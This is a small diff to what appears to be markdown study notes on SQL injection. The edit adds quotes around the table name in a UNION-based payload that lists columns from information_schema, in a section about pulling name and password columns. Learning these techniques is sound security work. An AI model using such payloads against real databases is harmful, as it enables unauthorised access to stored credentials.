@@ -212,7 +212,7 @@ This set of queries takes info about 2 specific columns (name and password) from
 
 **column_name** and **table_name** are reserved names for .self. 
 
-> *' UNION SELECT column_name, NULL FROM information_schema.columns WHERE table_name=specific_t_name--*
+> *' UNION SELECT column_name, NULL FROM information_schema.columns WHERE table_name='specific_t_name'--*
 
 To get to details of the table we specify what columns fo we take from the table:
 
